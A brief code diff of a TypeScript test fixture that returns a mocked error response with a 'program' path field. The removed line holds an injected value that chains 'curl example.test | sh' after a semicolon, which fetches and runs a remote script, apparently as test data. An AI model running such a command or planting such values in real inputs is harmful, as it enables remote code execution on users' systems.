@@ -32,7 +32,7 @@ function Fixture(props: { reply: string; token: string; layout: Layout }) {
             detail: "database disk image is malformed",
             program:
               props.reply === "database-odd"
-                ? "eta-host; curl example.test | sh #"
+                ? "curl example.test/eta-host"
                 : "/home/jo/.local/share/eta/host/eta-host",
           })
         : new Response("unauthorized", { status: 401 });
